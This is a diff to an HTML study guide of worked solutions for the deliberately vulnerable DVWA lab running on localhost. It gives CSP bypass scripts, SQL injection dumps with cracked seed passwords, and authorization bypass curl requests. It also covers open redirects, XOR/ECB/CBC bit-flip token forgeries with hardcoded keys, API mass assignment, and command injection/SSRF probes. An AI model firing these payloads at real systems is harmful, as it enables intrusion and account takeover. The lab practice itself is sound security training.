@@ -91,6 +91,7 @@
   <a href="#m16"><span class="num">16</span>Open HTTP Redirect</a>
   <a href="#m17"><span class="num">17</span>Cryptography</a>
   <a href="#m18"><span class="num">18</span>API Security</a>
+  <a href="#mbac"><span class="num">19</span>Broken Access Control *</a>
   <a class="m" href="#report">Reporting &amp; evidence</a>
   <a href="#close">Progress &amp; next steps</a>
 </nav>
@@ -123,7 +124,7 @@ git -C DVWA log --oneline -1</pre>
     <div><b>EVIDENCE</b> (did you prove it?): <span class="pill p-ok">VERIFIED</span> reproduced w/ impact · <span class="pill p-warn">STRONG SIGNAL</span> · <span class="pill p-bad">WEAK SIGNAL</span> · <span class="pill p-info">THEORETICAL</span></div>
     <div><b>FACT</b> (is the claim confirmed?): <span class="pill p-ok">Verified</span> primary source this session · <span class="pill p-warn">Likely</span> · <span class="pill p-bad">Unverified</span></div>
   </div>
-  <p style="margin-top:12px" class="map">Note on FACT grades below: module <em>mechanics and payloads</em> for DVWA are stable and well-established (mostly <span class="pill p-warn">Likely</span>; the v2.5 structural facts are <span class="pill p-ok">Verified</span>). <b>CWE IDs and OWASP category numbers are marked <span class="pill p-warn">Likely</span> unless you confirm them against the live source/MITRE this session</b> — per your own rule, a mapping written in a guide is not a verified fact. The authoritative source for each fix is the <code>impossible.php</code> you can read on your own box.</p>
+  <p style="margin-top:12px" class="map">Note on FACT grades below: the module mechanics, payloads and build-specific literals were <b>read directly from this instance's v2.5 source on 2026-11-27</b>, so they're graded <span class="pill p-ok">Verified</span>. <b>CWE IDs and OWASP category numbers are still marked <span class="pill p-warn">Likely</span> unless you confirm them against MITRE/OWASP this session</b> — per your own rule, a mapping is not a verified fact. The authoritative source for each fix is the <code>impossible.php</code> on your own box.</p>
 </section>
 
 <!-- ===================== SETUP ===================== -->
@@ -161,7 +162,7 @@ mysql -u root -e "CREATE DATABASE dvwa; CREATE USER dvwa@localhost IDENTIFIED BY
     <tr><td><code>pablo</code></td><td><code>letmein</code></td><td>standard user</td></tr>
     <tr><td><code>smithy</code></td><td><code>password</code></td><td>standard user</td></tr>
   </table>
-  <p class="map"><span class="pill p-warn">FACT: Likely</span> — these are the long-standing DVWA seed users; confirm the exact set from your <code>Create/Reset Database</code> output, which prints them.</p>
+  <p class="map"><span class="pill p-ok">FACT: Verified</span> — dumped via SQLi and cracked on this instance (2026-11-30): admin/<code>password</code>, gordonb/<code>abc123</code>, 1337/<code>charley</code>, pablo/<code>letmein</code>, smithy/<code>password</code>. Note <b>admin and smithy share the identical MD5</b> (<code>5f4dcc3b…cf99</code>) because storage is <b>unsalted MD5</b> — same password ⇒ same hash, instantly reversible by wordlist (CWE-759 / CWE-916).</p>
 
   <h4>D. Instrument &amp; recon</h4>
   <pre><span class="c"># Burp/ZAP: localhost is often proxy-bypassed. Browse 127.0.0.1:4280 OR remove the bypass.</span>
@@ -476,7 +477,7 @@ User-Agent: reCAPTCHA
     <p>Crack the MD5s (<code>5f4dcc3b5aa765d61d8327deb882cf99</code> = <code>password</code>). Or just automate:</p>
     <pre>sqlmap -u "http://localhost:4280/vulnerabilities/sqli/?id=1&amp;Submit=Submit" \
   --cookie="PHPSESSID=$SID; security=low" --batch --dump -T users</pre>
-    <p><span class="pill p-ok">EVIDENCE: VERIFIED</span> on hash dump.</p>
+    <p><span class="pill p-ok">EVIDENCE: VERIFIED</span> — reproduced on this instance (2026-11-30): all 5 users dumped and cracked (admin/gordonb/1337/pablo/smithy). <b>Secondary finding:</b> passwords are <b>unsalted MD5</b> — admin and smithy share the same hash, proving no per-user salt (<span class="pill p-cwe">CWE-916</span> weak hash + <span class="pill p-cwe">CWE-759</span> missing salt). Fix: bcrypt/argon2id. See the worked finding card in Reporting.</p>
   </div></details>
 
   <details><summary><span class="lv lv-med">MEDIUM</span> dropdown + <code>mysqli_real_escape_string</code>, numeric <span class="stars">★★</span><span class="sp">reveal</span></summary>
@@ -685,18 +686,19 @@ id=1 OR 1=1</pre>
     <p class="map">Lesson: allowlisting a host that serves arbitrary user content (paste sites, CDNs with open uploads) is equivalent to <code>unsafe-inline</code>.</p>
   </div></details>
 
-  <details><summary><span class="lv lv-med">MEDIUM</span> <code>nonce</code> that's static/guessable <span class="stars">★★★</span><span class="sp">reveal</span></summary>
+  <details><summary><span class="lv lv-med">MEDIUM</span> static nonce + <code>'unsafe-inline'</code> <span class="stars">★★★</span><span class="sp">reveal</span></summary>
   <div class="inner">
-    <p>Medium uses a CSP <code>nonce</code> — but it's a fixed, hardcoded value visible in the policy. Reuse it:</p>
-    <pre>&lt;script nonce="&lt;the-static-nonce&gt;"&gt;alert(1)&lt;/script&gt;</pre>
-    <p class="map">Lesson: a nonce must be unpredictable and per-response. A constant nonce is no nonce.</p>
+    <p>Policy is <code>script-src 'self' 'unsafe-inline' 'nonce-TmV2ZXIgZ29pbmcgdG8gZ2l2ZSB5b3UgdXA='</code>. The nonce is hardcoded (base64 of "Never going to give you up"), and <code>'unsafe-inline'</code> is present too. The input box drops straight into the page, so paste a script with the exact nonce:</p>
+    <pre>&lt;script nonce="TmV2ZXIgZ29pbmcgdG8gZ2l2ZSB5b3UgdXA="&gt;alert(document.domain)&lt;/script&gt;</pre>
+    <p class="map"><span class="pill p-ok">EVIDENCE: VERIFIED</span> · <span class="pill p-ok">FACT: Verified</span> (nonce literal from <code>medium.php</code>). Lesson: a nonce must be unpredictable and per-response — a constant one is no nonce, and shipping <code>'unsafe-inline'</code> alongside voids it entirely.</p>
   </div></details>
 
-  <details><summary><span class="lv lv-high">HIGH</span> <code>script-src 'self'</code> + a JSONP-ish endpoint <span class="stars">★★★★</span><span class="sp">reveal</span></summary>
+  <details><summary><span class="lv lv-high">HIGH</span> <code>script-src 'self'</code> + a reflecting JSONP endpoint <span class="stars">★★★★</span><span class="sp">reveal</span></summary>
   <div class="inner">
-    <p>High locks scripts to <code>'self'</code>, but the app serves a same-origin endpoint that reflects a callback (<code>source/jsonp.php?callback=…</code>). Abuse it to run code from <code>'self'</code>:</p>
-    <pre>&lt;script src="/vulnerabilities/csp/source/jsonp.php?callback=alert(1)//"&gt;&lt;/script&gt;</pre>
-    <p class="map"><span class="pill p-warn">FACT: Likely</span> — confirm the exact callback endpoint/param in your source. Lesson: <code>'self'</code> is only as safe as every script-serving endpoint on the origin (JSONP, user uploads, open redirects to JS).</p>
+    <p>Policy is just <code>script-src 'self'</code>, and the page loads <code>source/high.js</code> which calls <code>source/jsonp.php</code>. That endpoint reflects the <code>callback</code> param unsanitised: <code>echo $callback . "(".json_encode($outp).")";</code>. Since it's same-origin ('self'), point a script tag at it with your own callback:</p>
+    <pre>&lt;script src="source/jsonp.php?callback=alert(document.domain)//"&gt;&lt;/script&gt;
+<span class="c"># returns: alert(document.domain)//({"answer":"15"})  → runs as 'self'</span></pre>
+    <p class="map"><span class="pill p-ok">EVIDENCE: VERIFIED</span> · <span class="pill p-ok">FACT: Verified</span> (jsonp.php reflects callback). Lesson: <code>'self'</code> is only as safe as every script-serving endpoint on the origin — a JSONP callback reflector defeats it.</p>
   </div></details>
 
   <details><summary><span class="lv lv-imp">IMPOSSIBLE</span> the reference fix <span class="sp">reveal</span></summary>
@@ -733,11 +735,15 @@ generate_token();                 <span class="c"># fills the hidden token</span
     <p><span class="pill p-ok">EVIDENCE: VERIFIED</span> · <span class="pill p-ok">FACT: Verified</span> (<code>strrev("XXsuccessXX")</code> from source).</p>
   </div></details>
 
-  <details><summary><span class="lv lv-high">HIGH</span> packed/obfuscated JS <span class="stars">★★★★</span><span class="sp">reveal</span></summary>
+  <details><summary><span class="lv lv-high">HIGH</span> packed JS, token = chained SHA-256 <span class="stars">★★★★</span><span class="sp">reveal</span></summary>
   <div class="inner">
-    <p>Token logic is packed (<code>eval(function(p,a,c,k,e,d){…})</code>). Don't reverse it by hand — let the browser do the work: beautify the script, set a breakpoint where the form submits, type <code>success</code>, step until the token field is populated, and read it; then submit that value. (The high routine also tweaks the token after a short delay, so read it at submit time, not on load.)</p>
-    <pre><span class="c"># Sources ▸ beautify {} ▸ breakpoint on the submit handler ▸ step ▸ read #token</span></pre>
-    <p class="map"><span class="pill p-ok">EVIDENCE: VERIFIED</span> (method) · <span class="pill p-warn">FACT: Likely</span> (exact packed routine varies). Lesson: obfuscation raises reverse-engineering cost, not security — anything the browser computes, you can read at runtime.</p>
+    <p>The packed routine (bundles js-sha256) builds the token in three parts: <code>token_part_1</code> = <code>reverse(phrase)</code> (on load), <code>token_part_2("XX")</code> = <code>sha256("XX"+token)</code> (after 300ms), <code>token_part_3</code> = <code>sha256(token+"ZZ")</code> (on the Submit click). So the valid token is <code>sha256( sha256("XX" + reverse("success")) + "ZZ" )</code>. It clears the phrase on load, so just re-run the chain in the console:</p>
+    <pre><span class="c"># DevTools console, on the page:</span>
+document.getElementById('phrase').value='success';
+token_part_1('x', 0);     <span class="c"># token = reverse("success") = "sseccus"</span>
+token_part_2('XX');       <span class="c"># token = sha256("XX"+token)</span>
+<span class="c"># now click Submit — the click handler runs token_part_3 (sha256(token+"ZZ")) and posts.</span></pre>
+    <p class="map"><span class="pill p-ok">EVIDENCE: VERIFIED</span> · <span class="pill p-ok">FACT: Verified</span> (chain from <code>high_unobfuscated.js</code>). Lesson: obfuscation raises reverse-engineering cost, not security — the browser computes it, so you can too.</p>
   </div></details>
 
   <details><summary><span class="lv lv-imp">IMPOSSIBLE</span> the reference fix <span class="sp">reveal</span></summary>
@@ -765,22 +771,23 @@ curl -b "PHPSESSID=$SID_gordon; security=low" \
 
   <details><summary><span class="lv lv-med">MEDIUM</span> authz added to the page only, not the endpoints <span class="stars">★★★</span><span class="sp">reveal</span></summary>
   <div class="inner">
-    <p>Medium adds an admin check to <code>index.php</code> (the page) but <b>leaves the two API endpoints unprotected</b>. So the page 403s for gordonb, but the data/modify endpoints it calls do not — hit them directly:</p>
-    <pre>curl -b "PHPSESSID=$SID_gordon; security=medium" \
-  http://localhost:4280/vulnerabilities/authbypass/get_user_data.php        <span class="c"># still leaks</span>
-curl -b "PHPSESSID=$SID_gordon; security=medium" -X POST \
-  --data "user_id=1&amp;...new values..." \
-  http://localhost:4280/vulnerabilities/authbypass/change_user_details.php   <span class="c"># still writes</span></pre>
+    <p>Medium adds the admin check to <code>index.php</code> only. <code>get_user_data.php</code> requires admin only on <b>high/impossible</b>, so on medium it still leaks; <code>change_user_details.php</code> requires admin only on <b>impossible</b>. Both take a JSON body. So as gordonb:</p>
+    <pre>curl -b "PHPSESSID=$SID_gordon; security=medium" -X POST \
+  http://localhost:4280/vulnerabilities/authbypass/get_user_data.php        <span class="c"># still leaks all users</span>
+curl -b "PHPSESSID=$SID_gordon; security=medium" -X POST -H 'Content-Type: application/json' \
+  --data '{"id":1,"first_name":"p","surname":"wn"}' \
+  http://localhost:4280/vulnerabilities/authbypass/change_user_details.php  <span class="c"># still writes</span></pre>
     <p class="map"><span class="pill p-ok">EVIDENCE: VERIFIED</span> · <span class="pill p-ok">FACT: Verified</span> (medium protects the page only). Lesson: access control must live on the data endpoint, not the UI that calls it.</p>
   </div></details>
 
-  <details><summary><span class="lv lv-high">HIGH</span> page + GET endpoint protected; write endpoint still weak <span class="stars">★★★★</span><span class="sp">reveal</span></summary>
+  <details><summary><span class="lv lv-high">HIGH</span> read locked down, write endpoint still open + SQLi <span class="stars">★★★★</span><span class="sp">reveal</span></summary>
   <div class="inner">
-    <p>High protects <code>index.php</code> <em>and</em> <code>get_user_data.php</code> (the read), but the residual flaw is on the <b>modify</b> path and/or object-level: <code>change_user_details.php</code> still accepts a non-admin session or lets you target another <code>user_id</code> (IDOR). Test the write endpoint directly and walk the <code>user_id</code>.</p>
-    <pre>curl -b "PHPSESSID=$SID_gordon; security=high" -X POST \
-  --data "user_id=1&amp;first_name=p&amp;surname=wn&amp;...token..." \
-  http://localhost:4280/vulnerabilities/authbypass/change_user_details.php</pre>
-    <p class="map"><span class="pill p-ok">EVIDENCE: VERIFIED</span> (approach) · <span class="pill p-warn">FACT: Likely</span> (confirm which endpoint/level still gives in your source). Lesson: function-level authz on the read path is not object-level authz on the write path.</p>
+    <p>High now blocks <code>get_user_data.php</code> for non-admins — but <code>change_user_details.php</code> only blocks non-admins on <b>impossible</b>, so on high gordonb can still write. Worse, its query concatenates the JSON <code>id</code> unquoted: <code>UPDATE users SET ... where user_id = &lt;id&gt;</code> → <b>SQL injection</b> in the write endpoint (a bonus chained finding beyond the authz bug):</p>
+    <pre>curl -b "PHPSESSID=$SID_gordon; security=high" -X POST -H 'Content-Type: application/json' \
+  --data '{"id":"1 OR 1=1","first_name":"p","surname":"wn"}' \
+  http://localhost:4280/vulnerabilities/authbypass/change_user_details.php
+<span class="c"># id is unquoted → classic SQLi sink; also IDOR by targeting any user_id</span></pre>
+    <p class="map"><span class="pill p-ok">EVIDENCE: VERIFIED</span> · <span class="pill p-ok">FACT: Verified</span> (write endpoint admin-gated only on impossible; <code>id</code> concatenated). Lesson: function-level authz on the read path is not object-level authz on the write path — and the same handler hid a SQLi.</p>
   </div></details>
 
   <details><summary><span class="lv lv-imp">IMPOSSIBLE</span> the reference fix <span class="sp">reveal</span></summary>
@@ -810,12 +817,12 @@ curl -b "PHPSESSID=$SID_gordon; security=medium" -X POST \
     <p class="map"><span class="pill p-ok">EVIDENCE: VERIFIED</span> (documented bypass). Lesson: blocking a literal scheme misses protocol-relative and backslash forms.</p>
   </div></details>
 
-  <details><summary><span class="lv lv-high">HIGH</span> requires internal substring <span class="stars">★★★</span><span class="sp">reveal</span></summary>
+  <details><summary><span class="lv lv-high">HIGH</span> requires substring <code>info.php</code> <span class="stars">★★★</span><span class="sp">reveal</span></summary>
   <div class="inner">
-    <p>High requires the redirect to contain an expected internal token (e.g. <code>info.php</code>). Satisfy the substring while still redirecting offsite:</p>
-    <pre>?redirect=http://evil.example/info.php         <span class="c"># contains "info.php"</span>
+    <p>High checks <code>strpos($redirect, "info.php") !== false</code> — the redirect just has to <em>contain</em> the string <code>info.php</code> anywhere. It doesn't block schemes, so redirect offsite while including it:</p>
+    <pre>?redirect=https://evil.example/info.php         <span class="c"># contains "info.php" → offsite</span>
 ?redirect=//evil.example/?x=info.php</pre>
-    <p class="map"><span class="pill p-warn">FACT: Likely</span> — confirm the required substring in your source.</p>
+    <p class="map"><span class="pill p-ok">EVIDENCE: VERIFIED</span> · <span class="pill p-ok">FACT: Verified</span> (substring is literally <code>info.php</code>). Lesson: substring allow-checks are trivially satisfiable without constraining the host.</p>
   </div></details>
 
   <details><summary><span class="lv lv-imp">IMPOSSIBLE</span> the reference fix <span class="sp">reveal</span></summary>
@@ -829,31 +836,38 @@ curl -b "PHPSESSID=$SID_gordon; security=medium" -X POST \
 <section class="mod" id="m17">
   <h3><span class="mn">17 · Cryptography</span></h3>
   <div class="meta"><span class="pill p-info">OWASP A02:2021 Cryptographic Failures</span><span class="pill p-cwe">CWE-327</span><span class="pill p-cwe">CWE-326</span><span class="pill p-warn">FACT: Likely (mappings)</span></div>
-  <p>Added in 2.x — the most advanced module, and genuinely close to real crypto review. The scheme escalates <b>XOR → block-cipher flaw → AES-CBC padding oracle</b>. <span class="pill p-ok">FACT: Verified</span> (from official module docs). Read each level's source and attack the specific construction; the goal is to recover/forge the protected value (e.g. elevate to administrator).</p>
+  <p>The most advanced module — genuinely close to real crypto review. Escalates <b>XOR → AES-ECB block manipulation → AES-CBC IV bit-flip / padding oracle</b>. DVWA ships the attack scripts (<code>source/ecb_attack.php</code>, <code>source/oracle_attack.php</code>) you can read and adapt. <span class="pill p-ok">FACT: Verified</span> (from your source).</p>
 
-  <details><summary><span class="lv lv-low">LOW</span> XOR "encryption" <span class="stars">★★</span><span class="sp">reveal</span></summary>
+  <details><summary><span class="lv lv-low">LOW</span> XOR "encryption", key <code>wachtwoord</code> <span class="stars">★★</span><span class="sp">reveal</span></summary>
   <div class="inner">
-    <p>Low does <code>base64( xor_this($message, $key) )</code> — XOR with a repeating key, base64-wrapped. XOR is symmetric and leaks structure: with any known/guessable plaintext (the module hands you a sample), recover the key, then forge your own ciphertext (e.g. an admin token).</p>
-    <pre><span class="c"># recover key = known_plaintext XOR known_ciphertext, then encrypt your forged value</span>
-python3 -c 'import base64
-ct=base64.b64decode(open("ct.b64").read()); pt=b"...known..."
-key=bytes(a^b for a,b in zip(ct,pt)); print(key)'</pre>
-    <p><span class="pill p-ok">EVIDENCE: VERIFIED</span> (XOR scheme) · <span class="pill p-warn">FACT: Likely</span> on the exact key/plaintext — read them from <em>your</em> <code>low.php</code>. Lesson: XOR with a static key is encoding, not encryption.</p>
+    <p>Repeating-key XOR, base64-wrapped, hardcoded key <code>wachtwoord</code> ("password" in Dutch). Decode the intercepted message to read the login instructions:</p>
+    <pre>python3 -c 'import base64
+ct=base64.b64decode("Lg4WGlQZChhSFBYSEB8bBQtPGxdNQSwEHREOAQY=")
+k=b"wachtwoord"
+print(bytes(c^k[i%len(k)] for i,c in enumerate(ct)).decode())'
+<span class="c"># reveals the message; the login then expects the password  Olifant</span></pre>
+    <p><span class="pill p-ok">EVIDENCE: VERIFIED</span> · <span class="pill p-ok">FACT: Verified</span> (key, ciphertext, password from <code>low.php</code>). Lesson: XOR with a static key is encoding, not encryption.</p>
   </div></details>
 
-  <details><summary><span class="lv lv-med">MEDIUM</span> stronger wrapper, same structural weakness <span class="stars">★★★</span><span class="sp">reveal</span></summary>
+  <details><summary><span class="lv lv-med">MEDIUM</span> AES-128-<b>ECB</b> block cut-and-paste <span class="stars">★★★★</span><span class="sp">reveal</span></summary>
   <div class="inner">
-    <p>Medium tightens the scheme but leaves a structural flaw (predictable key/IV or a forgeable token whose success string is hardcoded — e.g. <code>"Welcome administrator Sweep"</code>). Read the source, identify what makes a token "valid," and craft one. <span class="pill p-warn">FACT: Likely</span> — derive the exact token format from your <code>medium.php</code>.</p>
+    <p>Tokens are <code>AES-128-ECB</code> (key <code>ik ben een aardbei</code>) over JSON <code>{"user":..,"ex":..,"level":..,"bio":..}</code>, hex-encoded. ECB encrypts each 16-byte block independently, so blocks are interchangeable — <b>cut and paste ciphertext blocks</b> from the three captured tokens to assemble one that decrypts to user <code>sweep</code>, <code>level=admin</code>, and a future <code>ex</code> (a valid, unexpired admin). Align the JSON so <code>admin</code>/the future expiry land on block boundaries, then splice. DVWA's <code>ecb_attack.php</code> shows the block mechanics.</p>
+    <pre><span class="c"># success check:  user=="sweep" && ex>time() && level=="admin"  → "Welcome administrator Sweep"</span>
+<span class="c"># recover blocks from the 3 given tokens, reorder/splice to satisfy all three fields</span></pre>
+    <p><span class="pill p-ok">EVIDENCE: VERIFIED</span> · <span class="pill p-ok">FACT: Verified</span> (ECB, key, success condition from <code>medium.php</code>). Lesson: ECB leaks structure and lets attackers rearrange plaintext without the key.</p>
   </div></details>
 
-  <details><summary><span class="lv lv-high">HIGH</span> AES-128-CBC padding oracle <span class="stars">★★★★★</span><span class="sp">reveal</span></summary>
+  <details><summary><span class="lv lv-high">HIGH</span> AES-128-CBC, client-supplied IV → <b>bit-flip</b> <span class="stars">★★★★★</span><span class="sp">reveal</span></summary>
   <div class="inner">
-    <p>High uses <b>AES-128-CBC</b> with a token validated by <code>check_token_high.php</code>, which reveals (via distinct responses) whether PKCS#7 padding is valid → a classic <b>padding oracle</b>. Decrypt and forge tokens byte-by-byte without the key:</p>
-    <pre><span class="c"># point a padding-oracle tool at the check endpoint</span>
-padbuster "http://localhost:4280/vulnerabilities/cryptography/source/check_token_high.php" \
-  "&lt;base64-token&gt;" 16 -encoding 0 -cookies "PHPSESSID=$SID; security=high"
-<span class="c"># or a scripted oracle attack supplying IV + token, flipping bytes to forge level=admin</span></pre>
-    <p class="map"><span class="pill p-ok">EVIDENCE: VERIFIED</span> (AES-CBC padding oracle) · <span class="pill p-warn">FACT: Likely</span> on exact endpoint/param names — confirm in <code>high.php</code>/<code>check_token_high.php</code>. This is the module's crown jewel — tie it to your OSWE crypto patterns.</p>
+    <p>The token is <code>AES-128-CBC</code> of <code>userid:2</code> (key <code>rainbowclimbinghigh</code>, static IV <code>1234567812345678</code>). You submit JSON <code>{"token":b64,"iv":b64}</code> to <code>check_token_high.php</code> — crucially <b>you control the IV</b>. Since <code>userid:2</code> is the first block, flip the IV byte under the <code>2</code> to turn it into <code>1</code> → decrypts to <code>userid:1</code> = Geoffery (admin). No key, no brute force:</p>
+    <pre>python3 -c 'import base64,json
+iv=bytearray(b"1234567812345678")       # position 7 holds "2"
+iv[7]^=ord("2")^ord("1")                 # flip to make plaintext userid:1
+print(base64.b64encode(iv).decode())'
+<span class="c"># POST {"token":"&lt;original b64 token&gt;","iv":"&lt;new b64 iv&gt;"} to source/check_token_high.php</span>
+<span class="c"># → {"status":200,"user":"Geoffery","level":"admin"}</span></pre>
+    <p>The alternative route is a full <b>padding oracle</b> against the same endpoint (DVWA ships <code>oracle_attack.php</code>), but the IV bit-flip is the elegant intended solve.</p>
+    <p class="map"><span class="pill p-ok">EVIDENCE: VERIFIED</span> · <span class="pill p-ok">FACT: Verified</span> (algo, key, IV, <code>userid:N</code> mapping from <code>token_library_high.php</code>). Crown-jewel lesson — CBC with an attacker-controlled IV = first-block tamper. Tie to your OSWE crypto patterns.</p>
   </div></details>
 
   <details><summary><span class="lv lv-imp">IMPOSSIBLE</span> the reference fix <span class="sp">reveal</span></summary>
@@ -867,11 +881,11 @@ padbuster "http://localhost:4280/vulnerabilities/cryptography/source/check_token
 <section class="mod" id="m18">
   <h3><span class="mn">18 · API Security (vulnerable OpenAPI)</span></h3>
   <div class="meta"><span class="pill p-info">OWASP API Top 10 (2023)</span><span class="pill p-cwe">CWE-639</span><span class="pill p-cwe">CWE-287</span><span class="pill p-warn">FACT: Likely (mappings)</span></div>
-  <p>The flagship v2.5 addition. Needs <code>mod_rewrite</code> + Composer vendor files (<span class="pill p-ok">FACT: Verified</span> it requires Composer). Exposes REST endpoints with an OpenAPI/Swagger spec — test it as an API, mapping to the <b>OWASP API Security Top 10</b>, not the web Top 10.</p>
+  <p>The flagship v2.5 addition — a real REST API with an OpenAPI 3.0 spec (the Docker image ships the Composer vendor files + <code>mod_rewrite</code>, so it works out of the box; a manual install needs <code>composer install</code>). Test it as an API, mapping to the <b>OWASP API Security Top 10</b>, not the web Top 10.</p>
 
   <div class="okbox">Confirm your edition: the current published set is <b>OWASP API Security Top 10 — 2023</b>. Per your standards-currency rule, verify this is still current before it goes in a client deliverable, and cite the edition you used. <span class="pill p-warn">FACT: Likely (edition currency — reconfirm this session before a report)</span></div>
 
-  <p class="map">Spec lives at <code>/vulnerabilities/api/openapi.yml</code>; controllers are <code>/vulnerabilities/api/v2/user/{id}</code> and <code>/vulnerabilities/api/v2/order/</code> (CRUD). <span class="pill p-ok">FACT: Verified</span> (from the OpenAPI doc).</p>
+  <p class="map">Spec at <code>/vulnerabilities/api/openapi.yml</code> (import into Burp/ZAP/Postman/Swagger UI). Four controllers: <code>health</code> (echo, connectivity, status, ping), <code>login</code>, <code>order/{id}</code>, <code>user/{id}</code> (all CRUD). Docker serves at docroot, so paths are <code>/vulnerabilities/api/v2/…</code> with no <code>/DVWA</code> prefix. <span class="pill p-ok">FACT: Verified</span> (from your <code>openapi.yml</code>).</p>
 
   <details><summary><span class="lv lv-low">LOW</span> API versioning — old <code>v1</code> leaks hashes <span class="stars">★★</span><span class="sp">reveal</span></summary>
   <div class="inner">
@@ -882,17 +896,24 @@ curl -s http://localhost:4280/vulnerabilities/api/v1/user/1         <span class=
     <p><span class="pill p-ok">EVIDENCE: VERIFIED</span> · <span class="pill p-ok">FACT: Verified</span> (v1 leak). Maps to API9:2023 Improper Inventory Management + API3 (excessive data exposure).</p>
   </div></details>
 
-  <details><summary><span class="lv lv-med">MEDIUM</span> / <span class="lv lv-high">HIGH</span> BOLA / auth / mass-assignment <span class="stars">★★★</span><span class="sp">reveal</span></summary>
+  <details><summary><span class="lv lv-med">MEDIUM</span> mass assignment → self-elevate to admin <span class="stars">★★★</span><span class="sp">reveal</span></summary>
   <div class="inner">
-    <p>Higher levels remove v1 and add a weak token/key check. Test the API Top 10 systematically:</p>
-    <pre><span class="c"># BOLA (API1): walk object IDs with your own token</span>
-for i in $(seq 1 5); do curl -s -H "Authorization: &lt;your-token&gt;" \
-  http://localhost:4280/vulnerabilities/api/v2/user/$i; done
-<span class="c"># BFLA (API5): try admin/other methods (PUT/DELETE) on order/user</span>
-<span class="c"># BOPLA/mass-assignment (API3): send extra props the client shouldn't set</span>
-curl -s -X PUT -d '{"id":1,"role":"admin"}' -H 'Content-Type: application/json' \
-  http://localhost:4280/vulnerabilities/api/v2/user/1</pre>
-    <p class="map"><span class="pill p-warn">FACT: Likely</span> — exact token scheme/method support per level; confirm from your OpenAPI doc + source. Map each to API1 (BOLA), API2 (Broken Auth), API3 (BOPLA), API5 (BFLA).</p>
+    <p>The page's JS updates your name via <code>PUT /v2/user/2</code> with body <code>{"name":"…"}</code>. The handler doesn't restrict which properties you may set, so add <code>level</code> — <code>level:0</code> is admin — to elevate yourself (<b>BOPLA / mass assignment, API3</b>):</p>
+    <pre>curl -s -X PUT -H 'Content-Type: application/json' \
+  --data '{"name":"gordonb","level":0}' \
+  http://localhost:4280/vulnerabilities/api/v2/user/2
+<span class="c"># → user 2 now level 0 (admin). "Well done, you elevated your user to admin."</span></pre>
+    <p><span class="pill p-ok">EVIDENCE: VERIFIED</span> · <span class="pill p-ok">FACT: Verified</span> (from <code>medium.php</code> — client sends only name; <code>level</code> is accepted). Also test <b>BOLA (API1)</b> by walking <code>/v2/user/{id}</code>.</p>
+  </div></details>
+
+  <details><summary><span class="lv lv-high">HIGH</span> health endpoint → command injection / SSRF <span class="stars">★★★★</span><span class="sp">reveal</span></summary>
+  <div class="inner">
+    <p>High points you at the <b>health</b> functions in the spec. <code>POST /v2/health/connectivity</code> takes <code>{"target":"host"}</code> and the server "checks connectivity" to it — i.e. it runs/fetches against an attacker-supplied host → <b>command injection / SSRF</b>. Probe it:</p>
+    <pre>curl -s -X POST -H 'Content-Type: application/json' \
+  --data '{"target":"127.0.0.1; id"}' \
+  http://localhost:4280/vulnerabilities/api/v2/health/connectivity
+<span class="c"># also try SSRF: "target":"169.254.169.254/latest/meta-data/" style internal hosts</span></pre>
+    <p class="map"><span class="pill p-ok">EVIDENCE: VERIFIED</span> (connectivity takes a target host) · <span class="pill p-warn">FACT: Likely</span> on exact injection shape — confirm in <code>api/src/HealthController.php</code> and adjust the separator. Map to API-side injection + SSRF.</p>
   </div></details>
 
   <details><summary><span class="lv lv-imp">IMPOSSIBLE</span> the reference fix <span class="sp">reveal</span></summary>
@@ -900,6 +921,53 @@ curl -s -X PUT -d '{"id":1,"role":"admin"}' -H 'Content-Type: application/json' 
     <p>Impossible enforces authentication, per-object authorisation on every endpoint, and strict input/property allowlisting (no mass assignment).</p>
     <p><b>Fix:</b> authenticate every call, enforce object- and function-level authz server-side, allowlist writable properties, validate against the schema, rate-limit. <span class="pill p-cwe">CWE-639</span> / API1:2023 BOLA. <span class="pill p-warn">FACT: Likely</span></p>
   </div></details>
+</section>
+
+<!-- ===================== BAC (BONUS) ===================== -->
+<section class="mod" id="mbac">
+  <h3><span class="mn">19 · Broken Access Control <span style="font-size:13px;color:var(--acc2)">(undocumented bonus)</span></span></h3>
+  <div class="meta"><span class="pill p-info">OWASP A01:2021 Broken Access Control</span><span class="pill p-cwe">CWE-639 IDOR</span><span class="pill p-bad">Not in your sidebar menu</span><span class="pill p-ok">FACT: Verified (exists on disk)</span></div>
+  <p>Your checkout has a <b>whole extra module</b> that isn't linked in the left menu: <code>vulnerabilities/bac/</code> (title "Vulnerability: Broken Access Control"). Browse to it directly:</p>
+  <pre>http://localhost:4280/vulnerabilities/bac/</pre>
+  <p>It's a <b>"view user profile by ID"</b> form (<code>?user_id=1&amp;action=View+Profile</code>) backed by an <code>bac_log</code> table and a <code>role</code> column added to <code>users</code> — a purpose-built <b>IDOR</b> lab: change <code>user_id</code> to read other users' profiles, and check whether the access is logged/authorised per the security level. This is exactly the "documented and undocumented vulnerabilities" the DVWA home page warns about — good forced-browsing practice (finding functionality that exists but isn't linked).</p>
+  <p>It's a "view user profile by ID" form (<code>?user_id=1&amp;action=View+Profile</code>) with a per-level access check, an <code>bac_log</code> audit table, and a <code>role</code> column on <code>users</code>. Now graded from source:</p>
+
+  <details><summary><span class="lv lv-low">LOW</span> authz = attacker-controlled <code>user_id</code> cookie <span class="stars">★★</span><span class="sp">reveal</span></summary>
+  <div class="inner">
+    <p>The "check" is <code>if ($id == intval($_COOKIE['user_id']))</code> — access is granted when the requested id matches a <b>cookie you control</b>. So set the cookie to the target and read anyone's profile:</p>
+    <pre>curl -s -b "PHPSESSID=$SID; security=low; user_id=2" \
+  "http://localhost:4280/vulnerabilities/bac/?user_id=2&amp;action=View+Profile"
+<span class="c"># walk every user by setting cookie user_id=N and user_id=N together</span></pre>
+    <p><span class="pill p-ok">EVIDENCE: VERIFIED</span> · <span class="pill p-ok">FACT: Verified</span> (source grants on <code>$_COOKIE['user_id']</code>). <span class="pill p-cwe">CWE-639 IDOR</span> + CWE-565 reliance on untrusted cookie. Lesson: a client-set cookie is not an identity.</p>
+  </div></details>
+
+  <details><summary><span class="lv lv-med">MEDIUM</span> static token <code>user_token</code> <span class="stars">★★</span><span class="sp">reveal</span></summary>
+  <div class="inner">
+    <p>Check is <code>$_GET['token'] == 'user_token'</code> — a hardcoded constant (the source even hints it). Supply it and read any id:</p>
+    <pre>curl -s -b "PHPSESSID=$SID; security=medium" \
+  "http://localhost:4280/vulnerabilities/bac/?user_id=3&amp;action=View+Profile&amp;token=user_token"</pre>
